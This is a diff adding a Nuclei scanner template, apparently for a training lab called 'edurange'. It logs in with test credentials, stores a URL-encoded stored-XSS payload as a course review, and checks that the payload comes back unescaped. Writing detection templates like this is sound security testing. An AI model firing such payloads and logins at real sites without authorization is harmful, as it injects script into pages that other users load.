@@ -1,0 +1,33 @@
+id: edurange-stored-xss
+info:
+  name: Stored XSS in course reviews
+  author: noospire
+  severity: high
+  tags: xss,stored,injection
+# Stateful: authenticate, store a unique payload as a review, then re-fetch the
+# course page and confirm the payload is rendered unescaped. cookie-reuse keeps
+# the session cookie from the login response across the later requests.
+http:
+  - raw:
+      - |
+        POST /login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        username=student.an&password=password1
+      - |
+        POST /courses/1/review HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        rating=5&comment=%3Cimg%20src%3Dx%20onerror%3Dalert%28%27STOREDXSS_NUCLEI_PROOF%27%29%3E
+      - |
+        GET /courses/1 HTTP/1.1
+        Host: {{Hostname}}
+
+    cookie-reuse: true
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "<img src=x onerror=alert('STOREDXSS_NUCLEI_PROOF')>"
